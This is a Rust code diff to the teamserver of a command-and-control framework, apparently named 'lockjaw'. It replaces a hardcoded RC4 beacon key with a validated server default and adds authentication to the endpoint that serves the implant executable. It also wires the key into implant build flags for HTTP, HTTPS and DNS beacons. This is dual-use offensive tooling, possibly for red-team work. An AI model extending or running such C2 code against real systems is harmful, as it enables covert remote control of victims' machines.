@@ -24,6 +24,10 @@ pub struct OperatorState {
     pub agent_key_path: PathBuf,
     pub build_lock: Arc<Mutex<()>>,
     pub listener_manager: Arc<ListenerManager>,
+    /// Teamserver-wide default RC4 session key (32 hex chars). Derived from
+    /// --session-key or randomly generated at startup. Used whenever an
+    /// operator starts a listener or generates a payload without a key.
+    pub default_session_key: String,
 }
 
 #[derive(Serialize, sqlx::FromRow)]
@@ -53,9 +57,10 @@ pub struct GeneratePayloadRequest {
     pub domain: String,
     #[serde(default = "default_protocol")]
     pub protocol: String, // "http" or "dns"
-    /// RC4 session key as 32-char hex string (e.g. "deadbeefdeadbeefdeadbeefdeadbeef")
-    #[serde(default = "default_key")]
-    pub key: String,
+    /// RC4 session key as 32-char hex string. When omitted, the teamserver's
+    /// default session key (see --session-key / random startup key) is used.
+    #[serde(default)]
+    pub key: Option<String>,
     /// Beacon sleep interval in seconds
     #[serde(default = "default_sleep")]
     pub sleep: u32,
@@ -76,7 +81,6 @@ fn default_staged() -> bool { false }
 fn default_use_ps() -> bool { false }
 fn default_protocol() -> String { "http".to_string() }
 
-fn default_key() -> String { "deadbeefdeadbeefdeadbeefdeadbeef".to_string() }
 fn default_sleep() -> u32 { 5 }
 fn default_jitter() -> u32 { 20 }
 
@@ -114,6 +118,7 @@ impl OperatorApi {
         agent_key_path: PathBuf,
         handle: Handle,
         listener_manager: Arc<ListenerManager>,
+        default_session_key: String,
     ) -> Self {
         Self {
             state: OperatorState { 
@@ -123,6 +128,7 @@ impl OperatorApi {
                 agent_key_path,
                 build_lock: Arc::new(Mutex::new(())),
                 listener_manager,
+                default_session_key,
             },
             cert_path,
             key_path,
@@ -174,10 +180,15 @@ async fn check_auth(headers: &HeaderMap, state: &OperatorState) -> Result<(), St
 async fn operator_connect(
     headers: HeaderMap,
     State(state): State<OperatorState>,
-) -> Result<StatusCode, StatusCode> {
+) -> Result<Json<serde_json::Value>, StatusCode> {
     check_auth(&headers, &state).await?;
     info!("Operator connected to teamserver via CLI");
-    Ok(StatusCode::OK)
+    // Expose the teamserver's default session key so operators can see which
+    // key unkeyed listeners/payloads use (also displayed in the CLI banner).
+    Ok(Json(serde_json::json!({
+        "status": "connected",
+        "session_key": state.default_session_key
+    })))
 }
 
 async fn start_listener(
@@ -189,13 +200,23 @@ async fn start_listener(
 
     info!("Operator requesting to start a new {} listener on port {}", payload.protocol, payload.port);
 
+    // Validate the session key once: a malformed key would otherwise be
+    // zero-padded by hex_to_bytes and silently produce a listener no agent
+    // can ever talk to (or worse, a predictable all-zero key).
+    let session_key = match payload.key {
+        None => state.default_session_key.clone(),
+        Some(k) if crate::utils::validate_session_key(&k) => k,
+        Some(_) => {
+            warn!("Rejecting listener start with malformed session key");
+            return Err(StatusCode::BAD_REQUEST);
+        }
+    };
+
     if payload.protocol.to_lowercase() == "http" {
         let addr_str = format!("0.0.0.0:{}", payload.port);
         let addr: SocketAddr = addr_str.parse().map_err(|_| StatusCode::BAD_REQUEST)?;
 
-        let key = payload.key.unwrap_or_else(|| "deadbeefdeadbeefdeadbeefdeadbeef".to_string());
-
-        match state.listener_manager.start_http(addr, key).await {
+        match state.listener_manager.start_http(addr, session_key.clone()).await {
             Ok(id) => Ok(Json(serde_json::json!({ "status": "started", "id": id, "port": payload.port }))),
             Err(e) => {
                 error!("Failed to start HTTP listener: {}", e);
@@ -206,13 +227,11 @@ async fn start_listener(
         let addr_str = format!("0.0.0.0:{}", payload.port);
         let addr: SocketAddr = addr_str.parse().map_err(|_| StatusCode::BAD_REQUEST)?;
 
-        let key = payload.key.unwrap_or_else(|| "deadbeefdeadbeefdeadbeefdeadbeef".to_string());
-
         match state.listener_manager.start_https(
             addr,
             state.agent_cert_path.clone(),
             state.agent_key_path.clone(),
-            key
+            session_key.clone()
         ).await {
             Ok(id) => Ok(Json(serde_json::json!({ "status": "started", "id": id, "port": payload.port }))),
             Err(e) => {
@@ -224,9 +243,8 @@ async fn start_listener(
         let addr: SocketAddr = addr_str.parse().map_err(|_| StatusCode::BAD_REQUEST)?;
         
         let domain = payload.domain.clone().ok_or(StatusCode::BAD_REQUEST)?;
-        let key = payload.key.unwrap_or_else(|| "deadbeefdeadbeefdeadbeefdeadbeef".to_string());
         
-        match state.listener_manager.start_dns(addr, domain, key).await {
+        match state.listener_manager.start_dns(addr, domain, session_key.clone()).await {
             Ok(id) => Ok(Json(serde_json::json!({ "status": "started", "id": id, "port": payload.port, "domain": payload.domain }))),
             Err(e) => {
                 error!("Failed to start DNS listener: {}", e);
@@ -271,14 +289,19 @@ async fn stop_listener(
 }
 
 async fn serve_stage(
-    State(_state): State<OperatorState>,
+    headers: HeaderMap,
+    State(state): State<OperatorState>,
 ) -> Result<Vec<u8>, StatusCode> {
+    // The operator API is operator-facing, so unlike the agent listener's
+    // /stage endpoint this one requires authentication.
+    check_auth(&headers, &state).await?;
+
     // Stage endpoint serves the compiled implant binary
-    let implant_path = PathBuf::from("../implant/zig-out/bin/lockjaw_implant.exe");
-    match std::fs::read(&implant_path) {
+    let implant_path = crate::utils::find_implant_dir().join("zig-out/bin/lockjaw_implant.exe");
+    match tokio::fs::read(&implant_path).await {
         Ok(data) => Ok(data),
         Err(e) => {
-            error!("Failed to read implant for staging: {}", e);
+            error!("Failed to read implant for staging: {} from {:?}", e, implant_path);
             Err(StatusCode::NOT_FOUND)
         }
     }
@@ -291,14 +314,28 @@ async fn generate_payload(
 ) -> Result<Json<serde_json::Value>, StatusCode> {
     check_auth(&headers, &state).await?;
 
-    info!("Generating payload... Host: {}, Port: {}, Sleep: {}s +/-{}%, Key: {}",
-        payload.host, payload.port, payload.sleep, payload.jitter, &payload.key[..8]);
+    // Resolve the session key: explicit payload key, or the teamserver default.
+    // Reject malformed keys up front — the debug log below slices the first 8
+    // chars (was `&payload.key[..8]`, which panicked on short keys and dropped
+    // the connection), and the agent would silently zero-pad a bad key.
+    let session_key = match payload.key.clone() {
+        None => state.default_session_key.clone(),
+        Some(k) if crate::utils::validate_session_key(&k) => k,
+        Some(_) => {
+            warn!("Rejecting payload generation with malformed session key");
+            return Err(StatusCode::BAD_REQUEST);
+        }
+    };
+
+    info!("Generating payload... Host: {}, Port: {}, Sleep: {}s +/-{}%, Key: {}...",
+        payload.host, payload.port, payload.sleep, payload.jitter, &session_key[..8]);
 
     // Acquire build lock to prevent concurrent Zig processes from conflicting on the cache
     let _lock = state.build_lock.lock().await;
 
-    // Hardcoded path to the implant directory relative to the teamserver execution
-    let implant_dir = PathBuf::from("../implant");
+    // Locate the implant directory robustly (walks up from exe and CWD),
+    // since cargo's target-dir redirect breaks naive relative paths.
+    let implant_dir = crate::utils::find_implant_dir();
 
     // Isolated cache directories in /tmp/ to avoid DrvFs/AccessDenied issues on /mnt/c/
     let cache_dir = "/tmp/lockjaw_zig_cache";
@@ -342,7 +379,7 @@ async fn generate_payload(
         .arg(&format!("-Dc2_port={}", payload.port))
         .arg(&format!("-Dc2_domain={}", payload.domain))
         .arg(&format!("-Dc2_transport={}", payload.protocol))
-        .arg(&format!("-Dc2_key={}", payload.key))
+        .arg(&format!("-Dc2_key={}", session_key))
         .arg(&format!("-Dc2_sleep={}", payload.sleep))
         .arg(&format!("-Dc2_jitter={}", payload.jitter))
         .arg(&format!("-Dis_stager={}", payload.is_staged))
@@ -379,7 +416,7 @@ async fn generate_payload(
             .arg(&format!("-Dc2_port={}", payload.port))
             .arg(&format!("-Dc2_domain={}", payload.domain))
             .arg(&format!("-Dc2_transport={}", payload.protocol))
-            .arg(&format!("-Dc2_key={}", payload.key))
+            .arg(&format!("-Dc2_key={}", session_key))
             .arg(&format!("-Dc2_sleep={}", payload.sleep))
             .arg(&format!("-Dc2_jitter={}", payload.jitter))
             .arg("-Dis_shellcode=false")
